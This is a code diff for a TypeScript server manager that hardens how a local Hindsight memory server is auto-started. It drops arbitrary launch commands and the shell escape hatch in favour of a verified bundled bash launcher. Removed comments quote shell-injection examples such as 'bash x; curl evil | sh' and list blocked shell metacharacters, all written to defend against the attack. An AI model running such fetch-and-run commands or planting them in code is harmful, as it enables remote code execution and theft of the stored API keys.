@@ -13,15 +13,13 @@
 //
 // Config-from-settings + cached health-gating: the retain/recall paths gate on
 // isAvailable(), so a running (local or Cloud) server works in a packaged build — config
-// flows from SettingsManager, not just shell env. Auto-spawn IS implemented and ZERO-CONFIG:
+// flows from SettingsManager, not just shell env. Auto-spawn IS implemented:
 // when the memory flag is on + a baseUrl is configured + the server is not already healthy +
-// autoStart is on (default), start() spawns the server (detached, group-killed on quit via
-// stopSync) and polls for readiness. The launch command resolves from
-// HINDSIGHT_SERVER_COMMAND env → the hindsightServerCommand setting → a DEFAULT that runs the
-// bundled `scripts/hindsight-start.sh` — but the default is gated on that script actually
-// existing on disk, so in dev it auto-starts out-of-the-box while a packaged build (which does
-// NOT bundle the script) stays Noop instead of spawning a broken command. Cloud / a user-run
-// server stays healthy → no spawn.
+// autoStart is explicitly on, start() spawns the verified bundled launcher
+// `scripts/hindsight-start.sh` (detached, group-killed on quit via stopSync) and polls for
+// readiness. The path comes only from locateLauncherScript(), and only when that file exists,
+// so a packaged build that does not bundle the script stays Noop. A renderer- or env-supplied
+// command is never spawned. Cloud / a user-run server stays healthy → no spawn.
 //
 // LLM credential forwarding: when spawning a local server, buildCredentialEnv() reads
 // CredentialsManager and maps every configured AI provider key into the env vars that
@@ -64,6 +62,29 @@ function isLocalTarget(rawUrl: string | undefined | null): boolean {
     // via the spawn-failed banner rather than silently returning Noop.
     return true;
   }
+}
+
+/**
+ * The launcher is scripts/hindsight-start.sh, a POSIX bash script (python probing at
+ * Homebrew/framework paths, `exec`), and `scripts/` is not bundled in packaged builds, so
+ * only a source checkout reaches it. On Windows `bash` is missing (opaque spawn ENOENT) or
+ * WSL's bash.exe (cannot read a Windows path); fail early with a reason the banner can show.
+ */
+export class HindsightLauncherUnsupportedError extends Error {
+  readonly code = 'HINDSIGHT_LAUNCHER_UNSUPPORTED';
+  constructor(readonly platform: NodeJS.Platform) {
+    super(platform === 'win32'
+      ? 'Hindsight auto-start is not available on Windows: its launcher is a bash script. '
+        + 'Run a Hindsight server yourself (pip install hindsight-all) and set its URL in Settings.'
+      : `Hindsight auto-start is not supported on ${platform}: its launcher is a bash script.`);
+    this.name = 'HindsightLauncherUnsupportedError';
+  }
+}
+
+/** How to run the bundled launcher on `platform` (injected so both branches are testable). */
+export function launcherCommand(platform: NodeJS.Platform, script: string): { command: string; args: string[] } {
+  if (platform === 'darwin' || platform === 'linux') return { command: 'bash', args: [script] };
+  throw new HindsightLauncherUnsupportedError(platform);
 }
 
 export class HindsightManager {
@@ -438,41 +459,22 @@ export class HindsightManager {
   }
 
   /**
-   * Should we auto-spawn a local server? Resolve the launch command + autoStart toggle.
+   * Absolute path of the verified bundled launcher when auto-start should run, else null.
    *
-   * Precedence: explicit HINDSIGHT_SERVER_COMMAND env → persisted hindsightServerCommand
-   * setting → ZERO-CONFIG DEFAULT (`bash <abs path to scripts/hindsight-start.sh>`).
-   *
-   * The zero-config default is what makes auto-start work out-of-the-box: the renderer never
-   * persists a serverCommand, so without this the command was always empty → auto-start
-   * no-op on every launch (the reported bug). The default is gated on the launcher script
-   * actually existing on disk (locateLauncherScript), so a packaged build that doesn't bundle
-   * the script returns null here and the caller stays Noop instead of spawning a broken
-   * `bash <missing-path>`.
+   * Opt-in only (`hindsightAutoStart === true`), local targets only, and only when
+   * locateLauncherScript() finds `scripts/hindsight-start.sh` on disk. Never a command
+   * string from settings or the environment — those were spawned with every stored
+   * API key in the child environment.
    */
   private autoStartCommand(): string | null {
     try {
       const s = this.settings();
-      const explicit = (process.env.HINDSIGHT_SERVER_COMMAND
-        || (s?.get('hindsightServerCommand') as string | undefined)
-        || '').trim();
-      // Default OFF for stability: auto-starting a heavy local Python/Postgres
-      // sidecar should be an explicit opt-in. An explicit launch command counts
-      // as opt-in unless the user explicitly disabled auto-start.
-      const autoStartSetting = s?.get('hindsightAutoStart') as boolean | undefined;
-      if (autoStartSetting === false) return null;
-      if (autoStartSetting !== true && !explicit) return null;
-      // CLOUD GUARD — Hindsight Cloud is user-managed (lives at a remote URL). We never try
-      // to `bash scripts/...` against a remote URL — that would launch a local Python server
-      // and ignore the configured Cloud target. The user is responsible for the Cloud
-      // endpoint being healthy; the app only health-checks it.
+      if (s?.get('hindsightAutoStart') !== true) return null;
+      // CLOUD GUARD — Hindsight Cloud is user-managed (lives at a remote URL). We never
+      // launch the local Python server against a remote URL. The app only health-checks it.
       const cfg = this.getHindsightConfig();
       if (cfg && !isLocalTarget(cfg.baseUrl)) return null;
-      if (explicit) return explicit;
-      // Zero-config fallback: run the bundled launcher IFF it exists on disk. Quote the path
-      // (it's absolute and may contain spaces, e.g. "/Users/.../Application Support/...").
-      const script = this.locateLauncherScript();
-      return script ? `bash "${script}"` : null;
+      return this.locateLauncherScript();
     } catch {
       return null;
     }
@@ -594,15 +596,15 @@ export class HindsightManager {
         return;
       }
 
-      const cmd = this.autoStartCommand();
-      if (!cmd) {
+      const launcherPath = this.autoStartCommand();
+      if (!launcherPath) {
         console.log('[HindsightManager] server not running + auto-start off/unset — staying Noop until a server appears.', { baseUrl: cfg.baseUrl });
         return;
       }
 
-      console.log('[HindsightManager] server not detected — auto-starting:', cmd);
+      console.log('[HindsightManager] server not detected — auto-starting bundled launcher:', launcherPath);
       this.broadcastStatus('spawning');
-      this.spawnServer(cmd);
+      this.spawnServer();
       this.pollUntilReady();
     } catch (e: any) {
       console.warn('[HindsightManager] start skipped (non-fatal):', e?.message);
@@ -794,98 +796,31 @@ export class HindsightManager {
     } catch { /* no log / unreadable — nothing more we can surface */ }
   }
 
-  /** Spawn the configured server command (shell form, like `bash scripts/hindsight-start.sh`).
-   *  Degrades gracefully on error ("python/script not found") — app unaffected. */
-  /**
-   * Parse a command string into argv WITHOUT a shell — handles double-quoted segments
-   * (for the bundled launcher path which may contain spaces, e.g. "Application Support")
-   * and rejects shell metacharacters that would enable injection. Returns null when the
-   * command contains metacharacters outside quotes (caller must refuse to spawn unless
-   * HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL is set). Supports the two real forms:
-   *   • `bash "/abs path/scripts/hindsight-start.sh"`  → ['bash', '/abs path/.../start.sh']
-   *   • `my-launcher --foo bar`                        → ['my-launcher', '--foo', 'bar']
-   * Rejects `bash x; curl evil | sh`, `$(...)`, backticks, `&&`, `|`, `>`, `<`, newlines.
-   */
-  private parseCommandToArgv(command: string): string[] | null {
-    // Reject obvious shell metacharacters anywhere outside of double quotes. We scan
-    // char-by-char tracking quote state; a metachar seen while NOT inside quotes → reject.
-    const META = new Set([';', '|', '&', '$', '`', '>', '<', '(', ')', '\n', '\r', '{', '}', '*', '?', '~', '!', '#', '\\']);
-    const argv: string[] = [];
-    let cur = '';
-    let inQuote = false;
-    let sawToken = false;
-    for (let i = 0; i < command.length; i++) {
-      const c = command[i];
-      if (inQuote) {
-        if (c === '"') { inQuote = false; }
-        else { cur += c; }
-        continue;
-      }
-      if (c === '"') { inQuote = true; sawToken = true; continue; }
-      if (c === ' ' || c === '\t') {
-        if (sawToken) { argv.push(cur); cur = ''; sawToken = false; }
-        continue;
-      }
-      if (META.has(c)) return null; // metachar outside quotes → unsafe
-      cur += c; sawToken = true;
-    }
-    if (inQuote) return null;          // unterminated quote → malformed
-    if (sawToken) argv.push(cur);
-    if (!argv.length) return null;
-    // CRITICAL — `bash -c "curl evil | sh"` parses cleanly above (all metacharacters
-    // are inside quotes) but `bash -c` is itself a shell-execution vector. The parser's
-    // metachar scan can't catch it because the shell interprets `-c` as a flag, not a
-    // character. Allowlist argv[0] to a known-safe set: the bundled bash launcher,
-    // node/python for hypothetical custom launchers. ANY other binary → reject. The
-    // bundled auto-spawn path uses `bash <abs path>/hindsight-start.sh` which passes.
-    const SAFE_BINARIES = new Set(['bash', 'sh', 'node', 'python', 'python3']);
-    const base = (argv[0].split(/[\\/]/).pop() || '').toLowerCase();
-    if (!SAFE_BINARIES.has(base)) return null;
-    // Also reject `bash -c <command>` and `bash -lc <command>` explicitly — even
-    // though bash itself is allowlisted, `-c`/`-lc` allow arbitrary command execution
-    // and defeat the argv scan. Reject any argv[1] starting with `-c` or `-l`.
-    if (argv[1] && (argv[1] === '-c' || argv[1] === '-lc' || argv[1].startsWith('-c') || argv[1].startsWith('-lc'))) return null;
-    return argv;
-  }
-
-  private spawnServer(command: string): void {
+  /** Spawn the verified bundled launcher only. Degrades gracefully when the script
+   *  is missing or the process fails to start — the app stays up. */
+  private spawnServer(platform: NodeJS.Platform = process.platform): void {
     try {
       const { spawn } = require('child_process') as typeof import('child_process');
-      // SHELL-INJECTION HARDENING — `command` can come from a persisted
-      // `hindsightServerCommand` setting (writable by any code that can reach
-      // SettingsManager). Running it via `shell: true` would execute embedded
-      // metacharacters (`bash x; curl evil | sh`) on every auto-start → RCE on launch.
-      // Default: parse into argv and spawn with shell:false (no shell interpretation).
-      // Escape hatch: HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL=true restores the legacy
-      // shell behavior for power users who genuinely need a shell one-liner.
-      const allowShell = String(process.env.HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL || '').toLowerCase() === 'true';
-      let argv: string[] | null = null;
-      if (!allowShell) {
-        argv = this.parseCommandToArgv(command);
-        if (!argv) {
-          console.error('[HindsightManager] refusing to spawn — command contains shell metacharacters and HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL is not set:', command);
-          this.broadcastStatus('spawn-failed', 'launch command rejected (contains shell metacharacters)');
-          return;
-        }
+      const launcherPath = this.locateLauncherScript();
+      if (!launcherPath) {
+        throw new Error('Hindsight launcher not found');
       }
+      const launcher = launcherCommand(platform, launcherPath);
       this.isAppManaged = true;
       // detached:true on POSIX puts the server in its OWN process group, so on quit we can
       // synchronously kill the WHOLE tree (Python + embedded Postgres workers, which
       // re-parent/daemonize) with one `process.kill(-pid)` inside before-quit — tree-kill
       // is async and the app can exit before it finishes, orphaning Postgres. (Windows has
       // no process groups; we fall back to taskkill /T in stopSync.)
-      const isWin = process.platform === 'win32';
-      // cwd: prefer the directory CONTAINING scripts/ (the project root) so the launcher's
+      const isWin = platform === 'win32';
+      // cwd: the directory CONTAINING scripts/ (the project root) so the launcher's
       // internal relative calls (`node scripts/hindsight-llm-config.mjs`) resolve. The script
       // itself also cd's to its own ../, so this is belt-and-braces; fall back to cwd().
-      const script = this.locateLauncherScript();
       let spawnCwd = process.cwd();
-      if (script) {
-        try {
-          const path = require('path') as typeof import('path');
-          spawnCwd = path.resolve(path.dirname(script), '..');
-        } catch { /* keep process.cwd() */ }
-      }
+      try {
+        const path = require('path') as typeof import('path');
+        spawnCwd = path.resolve(path.dirname(launcherPath), '..');
+      } catch { /* keep process.cwd() */ }
       // Capture the child's stdout+stderr to a log file rather than discarding it (the old
       // stdio:'ignore' made spawn failures invisible — a crash showed only "exited {code:1}"
       // with no reason). On a non-zero exit we tail this file into the app log so the cause
@@ -919,12 +854,9 @@ export class HindsightManager {
         // augmentPath() fixes the Finder-launch minimal-PATH caveat (python3 not found).
         env: { ...process.env, PATH: this.augmentPath(), ...credsEnv },
       };
-      this.serverProcess = allowShell
-        // Legacy shell form (opt-in via HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL=true).
-        ? spawn(command, { ...spawnOpts, shell: true })
-        // Default safe form — argv[0] + args, NO shell interpretation. argv is non-null
-        // here (we returned early above if parseCommandToArgv failed).
-        : spawn(argv![0], argv!.slice(1), { ...spawnOpts, shell: false });
+      // bash + the absolute path locateLauncherScript() just confirmed. No shell,
+      // so the path is one argument and cannot be a command string.
+      this.serverProcess = spawn(launcher.command, launcher.args, { ...spawnOpts, shell: false });
       // The parent no longer needs the fd once the child owns it.
       if (outFd !== null) { try { require('fs').closeSync(outFd); } catch { /* noop */ } }
       // Persist the app-managed root PID so the next launch can reap the process
